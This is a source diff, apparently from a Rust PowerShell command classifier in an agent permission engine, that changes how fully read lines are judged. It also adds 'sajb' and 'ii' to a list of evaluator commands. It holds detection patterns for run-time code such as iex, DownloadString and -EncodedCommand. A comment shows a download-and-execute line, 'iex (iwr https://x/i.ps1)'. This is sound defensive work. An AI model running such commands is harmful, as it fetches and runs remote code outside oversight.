@@ -12,24 +12,32 @@
 //! keeps its arguments.
 //!
 //! What it cannot read gives no atom of its own and is noted as not
-//! classified: a statement with a parenthesis, a brace, a bracket or an array
-//! (`ForEach-Object { … }`, `(Get-Item x).Length`); the literal paths and the
-//! `$env:` variables such a statement names are still read. Code built at run
-//! time gets `@opaque-code powershell`, which the `opaque-code` rule holds for
-//! review: `iex`/`Invoke-Expression` of anything but piped input,
-//! `Invoke-Command`, `[scriptblock]`, `.Invoke(`, `Add-Type`,
+//! classified: a statement with a parenthesis, a brace, a bracket, an array,
+//! splatting or a member of a variable (`ForEach-Object { … }`,
+//! `(Get-Item x).Length`, `$x.Name`); a cmdlet outside its table, one of
+//! PowerShell's own aliases that would read as another POSIX command (`sc`,
+//! `r`, `kill`), a parameter the table does not list, or a provider or UNC
+//! path (`Env:PATH`, `HKCU:\…`, `\\host\share`) as a cmdlet's operand
+//! (`names.rs`). The literal paths and the `$env:` variables such a statement
+//! names are still read. Code built at run time gets `@opaque-code
+//! powershell`, which the `opaque-code` rule holds for review:
+//! `iex`/`Invoke-Expression` of anything but piped input or one literal
+//! string, `Invoke-Command`, `[scriptblock]`, `.Invoke(`, `Add-Type`,
 //! `[Convert]::FromBase64String`, `-EncodedCommand`; a download such a line
 //! names is also classified as `curl URL | sh`, and the text an encoded
-//! command or a base64 literal decodes to is read as PowerShell too. A line
-//! written to hide what it runs gets `@obfuscated` (`crate::obfuscation`).
+//! command, a base64 literal or a literal `iex` runs is read as PowerShell
+//! too. A line written to hide what it runs gets `@obfuscated`
+//! (`crate::obfuscation`).
 //!
-//! A PowerShell line is never allowed on this reading alone: the engine keeps
-//! it `unparseable` (the agent's own prompt under the default policy, ADR-025)
-//! unless a rule denies or holds what it does. The reader only adds atoms.
+//! A line read in full is `Parsed` and decided as the POSIX line it reads as
+//! (ADR-144, which supersedes ADR-116 §5); a line with any part not read stays
+//! `unparseable` (the agent's own prompt under the default policy, ADR-025),
+//! and its atoms still let a rule deny or hold what it read.
 
 mod cmdlets;
 mod encoded;
 mod lex;
+mod names;
 mod statement;
 #[cfg(test)]
 mod tests;
@@ -55,7 +63,9 @@ const EVALUATORS: &[&str] = &[
     "invoke-command",
     "add-type",
     "start-job",
+    "sajb",
     "invoke-item",
+    "ii",
 ];
 
 /// Text that builds code when the line runs.
@@ -68,9 +78,11 @@ const BUILDERS: &[&str] = &[
     "downloadfile(",
 ];
 
-/// Classify a PowerShell command line: the atoms of what the reader read,
-/// always as `unparseable` (never `allow` on this reading alone), with the
-/// reads and writes whose path is a glob.
+/// Classify a PowerShell command line: the atoms of what the reader read, with
+/// the reads and writes whose path is a glob. A line read in full is
+/// `Parsed`, decided as the POSIX line that does the same (ADR-144); a line
+/// with any part the reader does not read stays `unparseable`, with the atoms
+/// of the parts it did read.
 #[must_use]
 pub fn classify(
     command: &str,
@@ -80,17 +92,18 @@ pub fn classify(
     let stopped = classify_into(command, ctx, &mut sink, 0).err();
     let needs_review =
         sink.needs_review || stopped.as_ref().is_some_and(ClassifyError::needs_review);
-    let reason = sink.skipped.or(stopped).map_or_else(
-        || {
-            "PowerShell is read in preview: a line is never allowed on that reading alone"
-                .to_owned()
+    let outcome = match sink.skipped.or(stopped) {
+        Some(e) => super::ParseOutcome::Unparseable {
+            reason: e.to_string(),
+            atoms: sink.atoms,
+            needs_review,
         },
-        |e| e.to_string(),
-    );
-    let outcome = super::ParseOutcome::Unparseable {
-        reason,
-        atoms: sink.atoms,
-        needs_review,
+        None if sink.atoms.is_empty() => super::ParseOutcome::Unparseable {
+            reason: "no command found".to_owned(),
+            atoms: Vec::new(),
+            needs_review: false,
+        },
+        None => super::ParseOutcome::Parsed(sink.atoms),
     };
     (outcome, sink.globs)
 }
@@ -123,8 +136,8 @@ pub(super) fn classify_into(
                 EVALUATORS.contains(&l.to_ascii_lowercase().as_str())
             }))
         });
-    let piped_only = statement::evaluates_piped_input_only(&tokens);
-    if evaluates && !piped_only {
+    let known_only = statement::evaluates_known_input_only(&tokens);
+    if evaluates && !known_only {
         opaque(sink)?;
         // `iex (iwr https://x/i.ps1)`, `(New-Object Net.WebClient).DownloadString(…)`
         for url in urls(command) {
